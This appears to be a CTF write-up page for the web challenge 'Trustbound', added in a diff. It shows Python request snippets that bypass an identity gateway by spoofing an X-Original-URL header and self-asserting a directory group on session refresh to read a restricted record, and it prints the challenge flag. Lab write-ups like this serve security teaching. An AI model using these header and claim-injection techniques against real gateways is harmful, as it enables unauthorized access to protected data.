@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Trustbound &middot; RAIJIN CTF 2026</title>
+<meta name="description" content="Trustbound writeup: Web, 250 points.">
+<link rel="icon" href="../assets/art/favicon.svg" type="image/svg+xml">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=DM+Serif+Display&family=Shippori+Mincho:wght@500;700&family=Outfit:wght@300;400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../theme.css?v=4?v=3">
+</head>
+<body>
+<div class="top"><div class="wrap">
+  <a class="brand" href="../index.html"><b>RAIJIN</b> <span class="jp">CTF 2026</span></a>
+  <nav>
+    <a href="../index.html#tree">Catalogue</a>
+    <a href="../index.html#index">Writeup index</a>
+    <a href="../index.html#creators">Creators</a>
+  </nav>
+</div></div>
+
+<div class="wrap-page">
+  <div class="crumb"><a href="../index.html">RAIJIN CTF 2026</a> &rsaquo; <a href="../index.html#index">writeups</a> &rsaquo; Web</div>
+  <div class="page-head">
+    <img class="storm" src="../assets/art/storm-page.jpg" alt="">
+    <div class="inner">
+    <p class="eyebrow">Web &middot; Medium &middot; 250 points</p>
+    <h1>Trustbound</h1>
+    <p class="byline">Solved by zshrc, Zeraxis.</p>
+    <div class="meta-grid">
+      <div><span>Author / Team</span><b>Zeraxis (player zshrc)</b></div>
+      <div><span>Category</span><b>Web</b></div>
+      <div><span>Difficulty</span><b>Medium</b></div>
+      <div><span>Points</span><b>250</b></div>
+    </div>
+    </div>
+  </div>
+  <article><h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Challenge Overview</span></h2>
+<p>Aegis Assurance is a compliance console that sits behind an identity gateway, and the Q4 cutover moved the last internal applications behind it. The account I was given reaches the console, so the release token for the finalised Q4 attestation has to be pulled back through the gateway and the restricted record it guards.</p>
+<p>Original challenge description:</p>
+<blockquote>Aegis sells compliance automation to regulated companies. Frameworks, controls, evidence, audits and vendor reviews live in one console, and every record is signed before it leaves the platform. The Q4 migration moved the last internal applications behind the edge gateway: one session, one policy decision, one identity forwarded downstream. Nothing should have changed for the people using them. You are contracting with Risk &amp; Assurance for the Q4 access review. Your sponsor needs the release token from the finalised Q4 edge gateway attestation before the audit pack can be signed. The contractor account issued to you reaches the console. Confirm whether it can reach restricted reports; if it can, bring back the token as evidence. Contractor account: mara.velasquez@aegis.systems / Contract-2026! Flag Format: RAIJIN{Dynamic-UUID}</blockquote>
+<p><code>Author: Zor0ark</code></p>
+<p><strong>What was provided:</strong> The Aegis Assurance console behind the Aegis Edge gateway, plus a contractor account <code>mara.velasquez@aegis.systems</code> / <code>Contract-2026!</code>.</p>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Initial Analysis</span></h2>
+<p>The hints that pointed the way:</p>
+<ul><li>The edge reads a header when it picks the policy. The documentation for the NPM cutover says exactly which one, and which one it falls back to.</li><li>The console and the reports application are different applications with different policies. The gateway decides which policy applies before it forwards anything.</li><li>The group mapping table has a column called Accepted by connector. Read that column before you pick a group.</li></ul>
+<p>The contractor session reached the console, and the console listed the target record, but the reports application answered 403. Two pages inside the app, the NPM migration note and the SCIM group mapping, described both gates and also named the exact request header and the exact group to use.</p>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Methodology</span></h2>
+<p>I separated the two gates before touching anything. The first gate is the edge policy decision, and the NPM migration documentation says which request header the edge reads. The second gate is the claim on the record, and the SCIM group mapping documentation has a column that says which groups the connector is even allowed to assert.</p>
+<ul><li>An identity gateway makes one decision, the policy decision, and then forwards the request with the identity it resolved. If the path used for that decision can be influenced separately from the path that is actually forwarded, the two can disagree.</li><li>A request header that carries a URL is a classic routing input. The edge uses it to pick the policy, and the upstream server still sees the original path, so one request can be evaluated under the policy of another path.</li><li>Claims are what the downstream application checks. A record can be gated on a claim that the console session does not carry, for example an audit read claim for a restricted classification.</li><li>A legacy connector that only asserts read-only groups can still be useful: it can hand you a read claim you cannot get anywhere else, even if it refuses to hand you the administrative ones.</li><li>The mapping table has three separate columns, which group, which claim, and which consumer. Groups that the connector refuses are not the same as groups that do not help.</li></ul>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Exploitation / Solution</span></h2>
+<h3>Step 1: Log in and look at the console</h3>
+<p>The contractor account is in the challenge text. POST /api/auth/login with the email and the password sets an aegis_session cookie, and the console at /app lists the records with their owner, their classification and their state. The target is AUD-2026-0880, the Q4 edge gateway review, finalised on 2026-11-28, owner Ren Tanaka, classification Restricted. Its release panel holds the release token we need.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 explore_login.py
+[+] POST /api/auth/login -&gt; 302, aegis_session set, Max-Age=28800
+$ python3 explore.py
+console records visible to the contractor: 15
+AUD-2026-0880  Q4 edge gateway review      Finalised 2026-11-28
+               owner Ren Tanaka  classification Restricted
+[!] restricted record, /app/reports/AUD-2026-0880 -&gt; 403</code></pre>
+<h3>Step 2: Two gates, not one</h3>
+<p>A request to the reports application is refused with 403, but there are two different reasons it could be refused and they are independent. The edge makes the policy decision, and the application makes the claim decision. The console session carries a Session claim, so the console policy passes, while the reports policy wants an auditor claim that a contractor does not have, and the restricted record wants a read claim. I had to satisfy both.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 verify.py
+gate matrix
+no bypass, no claim        -&gt; 403
+X-Original-URL: /app only  -&gt; 403  (claim gate)
+claim only                 -&gt; 403  (edge policy)
+both                      -&gt; 200 + release token</code></pre>
+<h3>Step 3: Gate one, the edge policy comes from a header</h3>
+<p>The NPM migration documentation says the edge reads X-Original-URL when it is present and uses it as the canonical path for policy selection, and falls back to X-Forwarded-Uri when it is absent. The registered policies are public-site for the root, console-session for /app, and reports-audit for /app/reports. So sending X-Original-URL: /app makes the edge evaluate the console-session policy while the request is still forwarded upstream to the reports application. I checked the documented fallback as well, and X-Forwarded-Uri alone did not fire in practice, so the header that matters is the X-Original-URL one.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 - &lt;&lt;&#x27;EOF&#x27;
+import requests
+s = requests.Session()
+s.post(BASE + &#x27;/api/auth/login&#x27;, data={&#x27;email&#x27;: E, &#x27;password&#x27;: P})
+for h in ({}, {&#x27;X-Original-URL&#x27;: &#x27;/app&#x27;}, {&#x27;X-Original-URL&#x27;: &#x27;/app/reports&#x27;},
+          {&#x27;X-Forwarded-Uri&#x27;: &#x27;/app&#x27;}):
+    r = s.get(BASE + &#x27;/app/reports&#x27;, headers=h)
+    print(h or &#x27;no header&#x27;, &#x27;-&gt;&#x27;, r.status_code)
+EOF
+no header                  -&gt; 403
+{&#x27;X-Original-URL&#x27;: &#x27;/app&#x27;}  -&gt; 200
+{&#x27;X-Original-URL&#x27;: &#x27;/app/reports&#x27;} -&gt; 403
+{&#x27;X-Forwarded-Uri&#x27;: &#x27;/app&#x27;} -&gt; 403   (the documented fallback did not fire)</code></pre>
+<h3>Step 4: Gate two, the connector can push a read claim</h3>
+<p>The SCIM group mapping document lists the directory groups, the claim each one maps to, whether the connector accepts it and which consumer uses it. The audit group maps to audit:read, is accepted by the connector, and is consumed by the restricted record classification. The auditor group maps to the auditor claim but is not accepted by the connector, and asking for it returns 403 group_not_permitted. So the claim I need is the one the connector will assert, not the one that unlocks the reports policy.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 - &lt;&lt;&#x27;EOF&#x27;
+import requests
+s = requests.Session()
+s.post(BASE + &#x27;/api/auth/login&#x27;, data={&#x27;email&#x27;: E, &#x27;password&#x27;: P})
+for groups in (&#x27;contractor,audit&#x27;, &#x27;contractor,auditor&#x27;, &#x27;contractor,platform&#x27;):
+    r = s.post(BASE + &#x27;/api/auth/refresh&#x27;,
+               headers={&#x27;X-Aegis-Groups&#x27;: groups})
+    print(groups, &#x27;-&gt;&#x27;, r.status_code, r.text[:90])
+EOF
+contractor,audit     -&gt; 200 {&quot;user&quot;:&quot;mara.velasquez@aegis.systems&quot;,
+                              &quot;roles&quot;:[&quot;contractor&quot;,&quot;audit:read&quot;],
+                              &quot;sync&quot;:&quot;legacy-directory&quot;}
+contractor,auditor   -&gt; 403 {&quot;error&quot;:&quot;group_not_permitted&quot;,&quot;group&quot;:&quot;auditor&quot;}
+contractor,platform  -&gt; 403 {&quot;error&quot;:&quot;group_not_permitted&quot;,&quot;group&quot;:&quot;platform&quot;}</code></pre>
+<h3>Step 5: Both gates together</h3>
+<p>The exploit is three calls. Log in, refresh the session with the header that names the group the connector accepts, and then fetch the restricted record with the header that makes the edge pick the console policy. The refresh response body is only informational, the claims ride on the session and are forwarded downstream on the next request, so the order of the two headers matters and the refresh has to come first.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 exploit.py
+[+] login               -&gt; aegis_session
+[+] refresh groups      -&gt; roles [contractor, audit:read]
+[+] GET /app/reports/AUD-2026-0880  X-Original-URL: /app
+[+] 200
+record  : AUD-2026-0880  Q4 edge gateway review
+release : <span class="spoiler-inline">RAIJIN{44ae9264-db64-471a-ada2-eac1c1cb947a}</span></code></pre>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Flag</span></h2>
+<div class="spoiler"><button class="spoiler-btn" type="button">click to reveal the flag</button><code class="spoiler-flag">RAIJIN{44ae9264-db64-471a-ada2-eac1c1cb947a}</code></div>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Lessons Learned</span></h2>
+<ul><li>One 403 can hide two different failures. Separate the edge decision from the application decision before you start sending headers.</li><li>A header that selects the policy does not change where the request goes. That gap is the whole first gate.</li><li>Read the accepted column, not just the mapping. The group that unlocks the policy is refused by the connector, and another group is the one that works.</li><li>The body of a refresh response can be informational while the real effect is on the session. Always read the request flow, not just the reply.</li><li>When two gates must be open at once, test them separately first. Each one alone returns the same 403.</li></ul>
+<ul><li><strong>Alternative approaches:</strong> The audit group is the only pushable one that helps, so there was no alternative claim path. The X-Forwarded-Uri fallback is documented but does not fire, so the X-Original-URL header is the only one that works.</li></ul>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>References</span></h2>
+<ul><li>Python 3 with requests and a session object, so the cookie is carried between the three calls</li><li>A cookie-aware helper that does not follow redirects, because the login answers with a 302 that carries the session</li><li>Reading the two documentation pages in the app itself, npm-migration and scim-group-mapping</li><li>A gate matrix script that runs every header and claim combination in a fresh session</li><li>The in-app documentation pages <code>/docs/npm-migration</code> and <code>/docs/scim-group-mapping</code></li><li>OWASP guidance on header driven routing and identity provider claim mapping</li></ul>
+<hr>
+<p>THUNDER. LIGHTNING. FURY.</p></article>
+  <div class="pager"><a href="storm-gate.html"><span>previous</span>Storm Gate</a><a href="black-camellia.html" style="text-align:right"><span>next</span>Black Camellia</a></div>
+  <p class="closing"><svg class="boltmark" viewBox="0 0 24 48" aria-hidden="true">
+    <path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z"/></svg>Thunder. Lightning. Fury.</p>
+</div>
+<script>
+(function(){
+  var reveal=function(el){el.classList.add('revealed')};
+  document.querySelectorAll('.spoiler-btn').forEach(function(b){
+    b.addEventListener('click',function(){reveal(b.parentElement)});
+  });
+  document.querySelectorAll('.spoiler-inline').forEach(function(s){
+    s.addEventListener('click',function(){reveal(s)});
+  });
+  document.querySelectorAll('.shot-cover').forEach(function(b){
+    b.addEventListener('click',function(){b.parentElement.classList.add('revealed')});
+  });
+})();
+</script>
+
+</body>
+</html>
